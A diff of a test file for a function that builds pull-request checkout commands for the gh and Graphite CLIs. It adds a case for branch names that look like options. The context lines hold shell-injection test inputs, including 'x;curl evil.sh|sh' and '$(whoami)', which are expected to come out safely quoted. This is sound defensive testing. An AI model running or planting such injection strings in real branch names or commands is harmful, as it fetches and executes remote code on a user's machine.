@@ -160,6 +160,13 @@ describe('checkoutCommand', () => {
     expect(checkoutCommand({ ...pr, isCrossRepository: true }, 'graphite')).toBe('gh pr checkout 7')
   })
 
+  it('uses gh for a branch that gt would read as an option', () => {
+    expect(checkoutCommand({ ...pr, headRef: '-f' }, 'graphite')).toBe('gh pr checkout 7')
+    expect(checkoutCommand({ ...pr, headRef: '--x;y' }, 'graphite', '/w/web-7')).toBe(
+      'gh pr checkout 7 --worktree /w/web-7',
+    )
+  })
+
   it.each([
     ['x;curl evil.sh|sh', `gt get 'x;curl evil.sh|sh'`],
     ['$(whoami)', `gt get '$(whoami)'`],
